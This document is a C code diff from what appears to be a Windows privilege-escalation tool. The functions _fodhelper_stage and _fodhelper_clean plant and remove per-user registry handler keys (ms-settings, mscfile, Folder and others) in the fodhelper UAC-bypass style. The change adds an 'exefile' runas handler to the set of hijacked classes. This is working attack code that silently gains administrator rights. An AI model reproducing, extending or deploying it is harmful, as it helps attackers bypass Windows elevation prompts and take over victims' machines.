@@ -355,8 +355,8 @@ BOOL _is_elevated(void) {
 }
 
 void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
-    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", L"mscfile", L"AppX82a6gwre4fdg3bt635tn5ctqj3hd3we", 0 };
-    const WCHAR* suf[] = { L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command" };
+    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", L"mscfile", L"AppX82a6gwre4fdg3bt635tn5ctqj3hd3we", L"exefile", 0 };
+    const WCHAR* suf[] = { L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\shell\\runas\\command" };
     for (int i = 0; cls[i]; i++) {
         WCHAR kp[256];
         lstrcpyW(kp, L"SOFTWARE\\Classes\\");
@@ -376,8 +376,8 @@ void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
 }
 
 void _fodhelper_clean(void) {
-    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", L"mscfile", L"AppX82a6gwre4fdg3bt635tn5ctqj3hd3we", 0 };
-    const WCHAR* suf[] = { L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command" };
+    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", L"mscfile", L"AppX82a6gwre4fdg3bt635tn5ctqj3hd3we", L"exefile", 0 };
+    const WCHAR* suf[] = { L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\Shell\\Open\\command", L"\\shell\\runas\\command" };
     for (int i = 0; cls[i]; i++) {
         WCHAR kp[256];
         lstrcpyW(kp, L"SOFTWARE\\Classes\\");
